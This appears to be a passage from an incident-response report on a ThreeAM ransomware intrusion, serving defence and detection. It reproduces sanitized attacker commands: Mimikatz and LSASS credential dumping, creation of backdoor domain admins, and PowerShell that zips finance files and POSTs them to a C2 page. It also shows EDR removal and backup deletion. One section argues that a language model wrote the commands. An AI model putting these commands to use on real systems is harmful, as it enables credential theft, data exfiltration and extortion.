-The attacker saved the SECURITY and SYSTEM registry hives from the 2012 R2 domain controller with reg save (these hives contain hashed credentials and secrets), and ran Mimikatz, a well-known credential-dumping tool, renamed to sysmon64.exe to look like a legitimate monitoring binary (T1003 OS Credential Dumping, T1036 Masquerading). An attempt was made to dump the memory of LSASS (the Local Security Authority Subsystem Service, the Windows process that holds live credentials). Its outcome is unknown. The forensics team also saw the SAM and SECURITY hives dumped remotely over the winreg named pipe, which is how the RemoteRegistry service is reached, and found Mimikatz under several other names, among them svcstat.exe, two randomly named .tmp.exe files and a copy dropped in a buzzypdf application folder. Two backdoor domain-administrator accounts were created, by two separate routes, which made persistence redundant: one from the context of the school-management system’s backup job, the other over WinRM (Windows Remote Management, the remote PowerShell service) (T1136.002 Create Account: Domain Account, T1021.006 Windows Remote Management).
-
-Commands (sanitized, UTC). Note the second reg save: the same command repeated 40 seconds later with 2>&1 added. In the for /f line, the missing delims="","" is why rundll32 received K"" as the process ID.
-
-2026-09-14 15:55:24 cmd.exe /c ""reg save HKLM\SECURITY C:\Windows\Temp\sec.save /y"" 2026-09-14 15:55:25 cmd.exe /c ""reg save HKLM\SYSTEM C:\Windows\Temp\sys.save /y"" 2026-09-14 15:56:04 cmd.exe /c ""reg save HKLM\SECURITY C:\Windows\Temp\sec.save /y 2>&1"" 2026-09-14 16:59:27 cmd /c C:\Windows\Temp\sysmon64.exe ""log C:\Windows\Temp\mimi.log"" ""privilege::debug"" ""sekurlsa::logonpasswords"" ""lsadump::cache"" ""exit"" > C:\Windows\Temp\mimi_run.txt 2>&1 2026-09-14 17:02:38 cmd /c for /f ""tokens=2"" %a in ('tasklist /fi ""imagename eq lsass.exe"" /fo csv ^| more +1') do @rundll32.exe C:\Windows\System32\comsvcs.dll MiniDump %~a C:\Windows\Temp\ls.dmp full > C:\Windows\Temp\dmp.log 2>&1 2026-09-14 17:02:53 rundll32.exe C:\Windows\System32\comsvcs.dll MiniDump K"" C:\Windows\Temp\ls.dmp full 2026-09-14 19:06:14 net user library <redacted> /add /domain 2026-09-14 19:06:15 net group ""Domain Admins"" library /add /domain 2026-09-15 00:03:36 net user svc_bkpmon <redacted> /add /domain 2026-09-15 00:03:37 net group ""Domain Admins"" svc_bkpmon /add /domain
-
-Collection and Exfiltration Through the Registry (15 September)
-
-The second attempt at the backup-software credentials ran over DCOM/CIM (Windows remote-management interfaces for invoking actions on other machines), which are the transport for WMI (Windows Management Instrumentation, a built-in interface for running commands on remote machines) (T1047 Windows Management Instrumentation), and returned its results through the remote registry under HKLM\SOFTWARE\VC31 rather than over the network directly. This is the attempt that used the wrong port and authentication scheme, analyzed in the next section; its outcome is unknown. Forty files from a finance share were staged into registry values the same way, copied with robocopy to the unmanaged host (using the library account) and to another domain’s SYSVOL (using svc_bkpmon), zipped, and sent by HTTP POST to a page named rcv.aspx on the unmanaged host, which served as the attacker’s C2 (command-and-control, the channel an attacker uses to direct compromised machines) endpoint (T1074 Data Staged, T1112 Modify Registry, T1041 Exfiltration Over C2 Channel). Periodic alive HH:mm status messages went to the same endpoint. The registry-as-transport channel is an unusual choice and a strong indicator to hunt for.
-
-Commands (sanitized, UTC). The first line is the probe that created a scheduled task named VEEAMPROBE on the backup server, running as SYSTEM. The last two are the upload and the status message. The decoded script is reformatted for readability.
-
-2026-09-15 02:39:47 cmd /c schtasks /s <ip> /u svc_bkpmon /p <redacted> /create /tn VEEAMPROBE /tr ""cmd /c echo TASK-OK ^> C:\Windows\Temp\task_probe.txt"" /sc once /st 23:59 /ru SYSTEM /f ^> C:\Windows\Temp\st.txt 2^>^&1 ^& schtasks /s <ip> /u svc_bkpmon /p <redacted> /run /tn VEEAMPROBE ^>^> C:\Windows\Temp\st.txt 2^>^&1 2026-09-15 05:19:41 cmd /c net use \\<unmanaged-host>\C$ library /user:<domain3-netbios>\library <redacted> C:\Windows\Temp\rc.txt 2>&1 & robocopy ""<finance-share>\<folder>"" ""\\<unmanaged-host>\C$\Windows\Temp\rst\finance_mirror\<folder>"" /E /R:1 /W:1 /NFL /NDL >> C:\Windows\Temp\rc.txt 2>&1 & robocopy ""C:\<output-folder>"" ""\\<unmanaged-host>\C$\Windows\Temp\rst\finance_mirror\<output-folder>"" /E /R:1 /W:1 /NFL /NDL >> C:\Windows\Temp\rc.txt 2>&1 & net use \\<unmanaged-host>\C$ /d >> C:\Windows\Temp\rc.txt 2>&1 2026-09-15 05:22:21 powershell -NoProfile -EncodedCommand <Base64, 1984 chars> decoded: $files = Get-ChildItem '<finance-share>' -Recurse -File -ErrorAction SilentlyContinue | Where-Object { $_.Length -gt 0 -and $_.Length -lt 700KB -and $_.Extension -match '\.(txt|csv|dbf|mdb|xls|xlsx|pdf|doc|docx|xml|ini|log|tsv|rtf)$' } | Select-Object -First 40 $n = 0 foreach ($f in $files) { $n++ $vname = 'FIN' + $n.ToString('D3') try { $b = [Convert]::ToBase64String([IO.File]::ReadAllBytes($f.FullName)) if ($b.Length -lt 900000) { New-ItemProperty -Path HKLM:\SOFTWARE -Name $vname -Value ($f.FullName + '|' + $b) -PropertyType String -Force -ErrorAction Stop | Out-Null } } catch {} } New-ItemProperty -Path HKLM:\SOFTWARE -Name FINCOUNT -Value $n -PropertyType String -Force | Out-Null 2026-09-15 05:24:16 cmd /c net use \\<host>\SYSVOL /user:<domain2>\svc_bkpmon <redacted> > C:\Windows\Temp\rc2.txt 2>&1 & robocopy ""<finance-share>\<folder>"" ""\\<host>\SYSVOL\<domain>\scripts\finmirror"" /E /R:1 /W:1 /NFL /NDL /MAX:2048000 >> C:\Windows\Temp\rc2.txt 2>&1 & net use \\<host>\SYSVOL /d >> C:\Windows\Temp\rc2.txt 2>&1 2026-09-15 05:27:40 powershell -NoProfile -Command ""try { Compress-Archive -Path '<finance-share>\<folder>','<finance-share>\Backup','C:\<output-folder>' -DestinationPath C:\Windows\Temp\fin.zip -Force -ErrorAction Stop; $len=(Get-Item C:\Windows\Temp\fin.zip).Length; Invoke-WebRequest -Uri 'http://<unmanaged-host>/rcv.aspx?f=fin.zip' -Method Post -InFile C:\Windows\Temp\fin.zip -TimeoutSec 180 -UseBasicParsing | Out-Null; ('POSTED size=' + $len) | Out-File C:\Windows\Temp\posted.txt } catch { ('ERR ' + $_.Exception.Message) | Out-File C:\Windows\Temp\posted.txt }"" 2026-09-15 05:32:56 powershell -NoProfile -Command ""$t = Get-Date -Format HH:mm; $st = 'alive ' + $t; if (Test-Path C:\Windows\Temp\posted.txt) { $st = [IO.File]::ReadAllText(C:\Windows\Temp\posted.txt) } ; try { Invoke-WebRequest -Uri 'http://<unmanaged-host>/rcv.aspx?f=status.txt' -Method Post -Body $st -TimeoutSec 30 -UseBasicParsing | Out-Null } catch { 'postfail ' + $_.Exception.Message | Out-File C:\Windows\Temp\posted.txt -Append }""
-
-Domain Trusts and the Access Push (18 September)
-
-Within a roughly three-hour window the attacker joined three separate domains with two-way trusts and pushed the backdoor account’s access across the estate. This is the clearest worked example of the hybrid pattern, so it has its own section below rather than being narrated twice here.
-
-Loader Development and Encryption (19 September)
-
-An attempt to remove EDR, a standard step before encryption, ran on the file server as av_remove.ps1, then again as av_remove2.ps1 seven minutes later, and a third revision, av_remove3.ps1, is known from its hash (T1562.001 Impair Defenses). The scripts were aimed at Sophos and Bitdefender, and anti-tampering controls blocked the removal (Bitdefender TechZone, anti-tampering and detection evasion). Also on 19 September, a randomly named executable started by services.exe ran a psexec-ok marker command, which matches RemCom-based execution, the service implementation used by Impacket’s psexec module. A script loader was developed on one workstation through visible iterations and then deployed to about 40 machines using randomly named job*.cmd and cfg*.txt files, in a fixed order, at about 101 seconds per machine, repeating roughly every two hours (T1053.005 Scheduled Task). The ThreeAM encryptor (host.exe) then ran from 05:07 to 05:33, at 12 to 13 seconds per machine, deleting system-state backups as it went with wbadmin (T1486 Data Encrypted for Impact, T1490 Inhibit System Recovery). Three further install attempts (prx, prx2, prx3) followed on one server, and a persistent callback was left on the server running SQL Server.
-
-Commands (sanitized, UTC). The loader step writes step1.txt, step2.txt and step3.txt as it goes, which is the self-logging described in the next section. The -k value is withheld. It is not related to the data encryption: from what we analyzed, it serves two purposes, as an anti-sandbox check (the real sample only runs when the argument is supplied) and as a victim identification ID for the affiliate.”
-
-2026-09-19 00:27:22 cmd.exe /c powershell -NoProfile -ExecutionPolicy Bypass -File C:\Windows\Temp\av_remove.ps1 2026-09-19 00:34:23 cmd.exe /c powershell -NoProfile -ExecutionPolicy Bypass -File C:\Windows\Temp\av_remove2.ps1 2026-09-19 02:29:28 powershell -NoProfile -Command ""$d=[IO.File]::ReadAllText('C:\Windows\Temp\svc_data.txt');Set-Content C:\Windows\Temp\step1.txt $d.Length;$p='C:\Windows\Temp\svc_test.ps1';[IO.File]::WriteAllBytes($p,[Convert]::FromBase64String($d));Set-Content C:\Windows\Temp\step2.txt (Test-Path $p);powershell -NoProfile -ExecutionPolicy Bypass -File $p;Set-Content C:\Windows\Temp\step3.txt ""done rc=$LASTEXITCODE"""" 2026-09-19 04:49:48 services.exe > C:\Windows\<random-name>.exe 2026-09-19 04:49:50 cmd /c echo psexec-ok ^> C:\Windows\Temp\psx_mark.txt 2026-09-19 05:07:04 cmd.exe /c C:\Windows\Temp\1\host.exe -k <victim ID withheld> -s 15 2026-09-19 05:07:04 (child of host.exe) netsh.exe advfirewall firewall set rule group=""Network Discovery"" new enable=Yes 2026-09-19 05:15:18 (child of host.exe, on another machine) wbadmin.exe delete systemstatebackup -keepVersions:0 -quiet 2026-09-19 05:37:04 cmd.exe /c """"C:\Windows\Temp\prx_go.cmd"""" 2026-09-19 05:37:04 powershell -NoProfile -Command ""$d=[IO.File]::ReadAllText('C:\Windows\Temp\prx.txt');iex([Text.Encoding]::Unicode.GetString([Convert]::FromBase64String($d)))""
-
-Defender action: Alert on credential-reading access to backup-software databases and on reg save of the SECURITY, SYSTEM, or SAM hives (the SAM hive stores local account password hashes) by any process other than a known backup or administration job. Both are rare on a healthy network and both sat at the front of this intrusion.
-
-What the Commands Tell Us About the Model Behind Them
-
-This section addresses claim one only: whether a language model generated the commands. The evidence is presented in order of strength, and the strength is labeled. None of it bears on whether a program or a person carried each result back to the model.
-
-Errors a Writer Makes From Memory, Not From the Manual
-
-The strongest signal is a cluster of mistakes typical of generating commands from recalled knowledge rather than from documentation or trial and error.
-
-The backup-software call is the clearest. It reached for port 9392 with HTTP Basic authentication against the real credentials path, when Veeam’s REST examples use port 9419 and require an OAuth2 token. The specifics are the kind a manual or a working script would have supplied; a writer reconstructing the call from memory gets the shape right and the specifics wrong. We could not confirm whether that resource ever returns passwords at all.
-
-2026-09-15 02:41:25 powershell -NoProfile -Command ""[System.Net.ServicePointManager]::ServerCertificateValidationCallback={$true}; try { $r=Invoke-RestMethod -Uri 'https://<ip>:9392/api/v1/credentials' -Credential (New-Object PSCredential('svc_bkpmon',(ConvertTo-SecureString <redacted> -AsPlainText -Force))) -Authentication Basic -ErrorAction Stop; $r.data | ForEach-Object { $_.username + ' : ' + $_.password + ' | ' + $_.description } | Out-File C:\Windows\Temp\rest.txt } catch { ('ERR ' + $_.Exception.Message) | Out-File C:\Windows\Temp\rest.txt }""
-
-An LSASS-dump one-liner used for /f ""tokens=2"" over tasklist /fo csv output without specifying delims="","". In plain terms, the command tried to pull the second column of a comma-separated list but, without telling the parser that commas separate the columns, it grabbed the wrong fragment and passed the trailing K"" of a memory-size figure where a process ID belonged. It is the kind of delimiter parsing bug that compiles in the writer’s head and fails on the machine. The full command and the resulting rundll32 call, with the stray K"", are shown in the credential-dumping section above.
-
-Bash-style \$ escape sequences appeared inside Windows double-quoted PowerShell on 14, 15, and 19 September. That idiom belongs to Unix shells, not Windows ones. Its recurrence on three separate days (14, 15, and 19 September) is the point: this is a habit, not a one-off slip. One example, from 14 September:
-
-2026-09-14 17:01:40 powershell -c ""Get-CimInstance win32_service | Where-Object { \$_.StartName -and \$_.StartName -notmatch 'SYSTEM|LOCAL|NETWORK|NT ' } | Select Name,StartName,PathName | Format-Table -AutoSize | Out-File C:\Windows\Temp\svc2.txt -Width 250""
-
-Unix Habits in Windows Commands
-
-Three commands used 2>/dev/null, the Unix way of discarding error output, inside Windows command lines. All three fell in one 51-minute window on 13 September and the idiom never recurs. On its own it would be weak. Alongside the escape errors, it is consistent with a writer whos [truncated for CSV - full text is in the JSON export]"
